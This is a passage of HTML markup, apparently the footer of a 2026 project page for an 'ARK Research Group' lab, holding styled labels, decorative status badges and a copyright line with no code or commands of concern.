class="font-label-code-sm text-label-code-sm text-primary">Major Project — 2026</div></div><div class="space-y-space-xs"><div class="font-label-code-md text-label-code-md uppercase text-on-surface font-semibold">Core Research Group</div><div class="font-body-sm text-body-sm text-on-surface-variant">Autonomous Systems &amp; Neural Defense Lab</div><div class="font-body-sm text-body-sm text-on-surface-variant">Advisors: Systems Architecture Committee</div><div class="flex items-center gap-2 pt-1"><span class="w-2 h-2 rounded-full bg-secondary"></span><span class="font-label-code-sm text-label-code-sm text-on-surface">Status: Deployed to Latent Node 01</span></div></div></div><div class="flex flex-col sm:flex-row items-center justify-between pt-space-md bg-surface-container-low/40 px-space-md py-space-sm rounded-lg text-on-surface-variant font-label-code-sm text-label-code-sm"><div class="">© 2026 ARK Research Group. All cryptotext and retrieval hashes verified.</div><div class="flex items-center gap-space-md mt-2 sm:mt-0"><span class="text-on-surface-variant">AUDIT LOG: APPEND-ONLY</span><span class="text-secondary">GATEWAY: VERIFIED</span></div></div></div></footer>
+
+
+</body></html>
